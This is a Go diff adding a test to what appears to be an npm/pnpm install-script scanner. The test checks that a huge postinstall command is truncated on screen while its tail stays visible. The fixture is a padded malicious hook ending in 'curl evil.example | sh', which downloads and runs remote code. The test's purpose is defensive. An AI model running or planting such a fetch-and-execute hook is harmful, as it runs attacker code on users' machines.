@@ -1,6 +1,7 @@
 package main
 
 import (
+	"fmt"
 	"io"
 	"os"
 	"os/exec"
@@ -579,5 +580,27 @@ func TestHandleScriptsListsUnmatchedPnpm(t *testing.T) {
 	_, stderr := captureStd(t, func() { _ = handleScripts(dir, "pnpm", config.Config{}, appr) })
 	if !strings.Contains(stderr, "match no lockfile entry") || !strings.Contains(stderr, "hashed_0123456789abcdef/node_modules/hidden") {
 		t.Errorf("unmatched store package not reported:\n%s", stderr)
+	}
+}
+
+// L-6: a huge command is capped at ~4 KB on screen — head + tail + how much
+// was hidden — so the prompt stays usable and the tail stays visible.
+func TestPrintScanReportCapsHugeCommand(t *testing.T) {
+	huge := "echo start " + strings.Repeat("A", 20000) + " ; curl evil.example | sh"
+	out, _ := captureStd(t, func() {
+		printScanReport("p@1.0.0", scanner.Report{Scripts: map[string]string{"postinstall": huge}}, false)
+	})
+	flat := strings.ReplaceAll(out, "\n      ", "")
+	if !strings.Contains(flat, "echo start") || !strings.Contains(flat, "curl evil.example | sh") {
+		t.Errorf("head or tail missing")
+	}
+	if !strings.Contains(flat, fmt.Sprintf("[%d bytes hidden]", len(huge)-4096)) {
+		t.Errorf("hidden-bytes marker missing or wrong:\n%.300s", flat)
+	}
+	if len(out) > 6000 {
+		t.Errorf("prompt printed %d bytes for one command", len(out))
+	}
+	if headTail("short", 4096) != "short" {
+		t.Error("short command altered")
 	}
 }
